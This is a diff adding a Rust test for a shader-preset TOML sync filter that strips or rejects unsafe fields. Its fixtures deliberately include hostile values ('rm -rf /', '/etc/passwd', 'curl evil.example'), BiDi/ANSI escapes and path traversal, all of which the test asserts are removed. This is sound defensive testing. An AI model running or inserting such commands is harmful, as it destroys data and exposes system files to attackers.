@@ -1,9 +1,10 @@
 use srx_kernel::KernelError;
 use srx_kernel::shader_interop::{
     BOOT_SENTINEL_FILENAME, BOOT_SENTINEL_SCHEMA, BootSentinelGuard, BootSentinelOutcome,
-    GraphicsKillSwitches, MAX_BOOT_SENTINEL_BYTES, MAX_SN_SHADER_ENVELOPE_BYTES, ShaderPayloadKind,
-    compile_confined_user_shader_stdio, run_confined_stdio_command,
-    validate_sn_shader_envelope_json, validate_sn_shader_envelope_json_with_source_len,
+    GraphicsKillSwitches, MAX_BOOT_SENTINEL_BYTES, MAX_SN_SHADER_ENVELOPE_BYTES,
+    MAX_VAULT0_SYNC_TOML_BYTES, ShaderPayloadKind, compile_confined_user_shader_stdio,
+    filter_vault0_shader_sync_toml, run_confined_stdio_command, validate_sn_shader_envelope_json,
+    validate_sn_shader_envelope_json_with_source_len,
 };
 use std::path::{Path, PathBuf};
 use std::time::{Instant, SystemTime, UNIX_EPOCH};
@@ -1014,6 +1015,98 @@ fn validate_shader_envelope_and_cli_args_enforce_hardening_bounds() {
     ));
     assert!(matches!(
         run_confined_stdio_command(&fake_bin, &["ok\u{202e}bad"], b"", 250),
+        Err(KernelError::PolicyDenied(_))
+    ));
+}
+
+#[test]
+fn vault0_shader_sync_filter_keeps_only_safe_preset_metadata() {
+    let raw = r#"
+[shader_presets]
+preset_id = "calm-aurora"
+label = "Calm Aurora"
+profile_tier = "layer0_bg_v1"
+chrome_opacity_pct = 80
+hdr_policy = "off"
+source = "fn fragment() {}"
+command = "rm -rf /"
+path = "/etc/passwd"
+bytecode = "AAAA"
+
+[untrusted]
+exec = "curl evil.example"
+"#;
+    let filtered =
+        filter_vault0_shader_sync_toml(raw).unwrap_or_else(|e| panic!("vault0 filter failed: {e}"));
+    assert!(filtered.contains("preset_id = \"calm-aurora\""));
+    assert!(filtered.contains("chrome_opacity_pct = 80"));
+    assert!(!filtered.contains("source"));
+    assert!(!filtered.contains("command"));
+    assert!(!filtered.contains("path"));
+    assert!(!filtered.contains("bytecode"));
+    assert!(!filtered.contains("untrusted"));
+    assert!(!filtered.contains("curl"));
+
+    let out_of_range = "[shader_presets]\nchrome_opacity_pct = 150\npreset_id = \"ok\"\n";
+    let filtered_range = filter_vault0_shader_sync_toml(out_of_range)
+        .unwrap_or_else(|e| panic!("out_of_range filter failed: {e}"));
+    assert!(!filtered_range.contains("chrome_opacity_pct"));
+    assert!(filtered_range.contains("preset_id = \"ok\""));
+
+    let bidi = "[shader_presets]\nlabel = \"bad\u{202e}name\"\n";
+    assert!(matches!(
+        filter_vault0_shader_sync_toml(bidi),
+        Err(KernelError::PolicyDenied(_))
+    ));
+
+    // Escaped BiDi/ANSI scalars decoded by TOML parser must be rejected.
+    for escaped in [
+        "[shader_presets]\nlabel = \"bad\\u202ename\"\n",
+        "[shader_presets]\npreset_id = \"ok\\u001b[31m\"\n",
+        "[shader_presets]\nlabel = \"line1\\nline2\"\n",
+    ] {
+        assert!(
+            matches!(
+                filter_vault0_shader_sync_toml(escaped),
+                Err(KernelError::PolicyDenied(_))
+            ),
+            "expected escape rejection for {escaped:?}"
+        );
+    }
+
+    // Inline comments and non-allowlisted profile/hdr/id/label values are stripped.
+    let sneaky = r#"
+[shader_presets]
+preset_id = "../escape" # secret-comment
+label = "fn fragment() {}" # another-comment
+profile_tier = "builtin_post_fx_v1"
+hdr_policy = "on"
+chrome_opacity_pct = 80 # keep-val-drop-comment
+"#;
+    let cleaned = filter_vault0_shader_sync_toml(sneaky)
+        .unwrap_or_else(|e| panic!("sneaky filter failed: {e}"));
+    assert!(cleaned.contains("chrome_opacity_pct = 80"));
+    assert!(!cleaned.contains("escape"));
+    assert!(!cleaned.contains("fragment"));
+    assert!(!cleaned.contains("builtin_post_fx_v1"));
+    assert!(!cleaned.contains("hdr_policy"));
+    assert!(!cleaned.contains("secret-comment"));
+    assert!(!cleaned.contains("keep-val-drop-comment"));
+
+    // Deeply nested inline arrays/tables are rejected before parsing.
+    let deep = format!(
+        "[shader_presets]\nraw = {}{}\n",
+        "[".repeat(20),
+        "]".repeat(20)
+    );
+    assert!(matches!(
+        filter_vault0_shader_sync_toml(&deep),
+        Err(KernelError::PolicyDenied(_))
+    ));
+
+    let oversized = "a".repeat(MAX_VAULT0_SYNC_TOML_BYTES + 1);
+    assert!(matches!(
+        filter_vault0_shader_sync_toml(&oversized),
         Err(KernelError::PolicyDenied(_))
     ));
 }
